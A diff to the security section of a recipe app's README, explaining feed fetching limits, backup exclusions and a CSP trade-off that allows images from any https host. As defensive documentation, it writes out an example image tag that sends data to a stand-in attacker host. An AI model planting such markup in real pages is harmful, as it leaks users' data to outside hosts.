@@ -53,7 +53,24 @@ How it works:
   - The pages can't be shown inside another site.
   - A Content-Security-Policy allows only the app's own scripts and
     connections. HSTS isn't sent, because it would break the `http://`
-    ports.
+    ports. `Referrer-Policy: no-referrer` is sent with every response.
+  - **Images from any `https://` host (a trade-off).** The Feeds page shows
+    each post's thumbnail straight from the blog, so the main page's policy
+    allows images from any `https://` host. It can't be limited to the
+    Feeds page, which is part of the same page (`#feeds`), so it holds for
+    the whole app: a future bug that let markup into a page could load an
+    image from anywhere, e.g. `<img src="https://attacker.example/?d=…">`,
+    a way to send data out that the connection rules otherwise close.
+    Scripts and connections are still limited to the app, and no referrer
+    goes with such an image either. The What to eat? port keeps the strict
+    rule. The blog's host sees your device's address when the list is
+    shown, unless the recipe list is set to Titles (then no thumbnail is
+    loaded). Thumbnails are kept only from `https://` addresses with a
+    public-looking name: no IP address, user name, other port, `localhost`,
+    single-label or local name (`.local`, `.lan`, `.home`, `.internal`,
+    `.localhost`). The name isn't looked up, so one whose DNS points at a
+    LAN address isn't caught: the browser would send a blind GET there,
+    whose answer a page can't read.
 - **Everything that comes in is treated as hostile.**
   - **Uploads**: at most 20 MB, checked by their content rather than their
     file extension. A request is cut off as soon as it passes its limit
@@ -96,6 +113,12 @@ How it works:
   - **Downloaded pages**: at most 10 MB and 30 seconds in all, however
     slowly the server answers, from public addresses only; every redirect
     is checked again.
+  - **Feeds** go through the same fetcher and limits, from the site's page
+    to the feed it names and each post previewed or added; a refresh takes
+    at most 2 minutes, 4 feeds at a time, and at most 50 feeds can be added.
+    The feed parser never fetches anything itself. A feed with a document
+    type or entity declaration (DTD) is refused, and so are old Netscape
+    RSS 0.91 feeds, which carry one. Feed text is shown only as text.
   - **Outgoing connections** (mail, links, cPanel, Let's Encrypt) check the
     certificate against the image's current roots, and refuse chains
     through known-compromised CA keys (eMudhra, October 2026).
@@ -115,7 +138,9 @@ How it works:
   notification address and recent recipients, the HTTPS name and
   addresses, and `encryption.key`, `admin-password.json` and `data/https/`
   (the certificate and cPanel login). A backup still holds every recipe,
-  note and photo, unencrypted.
+  note and photo, unencrypted. Feed items other than dismissed ones are
+  left out too (they come back on the next refresh), and the feeds' cache
+  validators are cleared.
 - **The cPanel token** can only manage the one saved name through the app,
   but code running in the container would have the token itself: give it
   an expiry date and, where cPanel allows it, DNS access only.
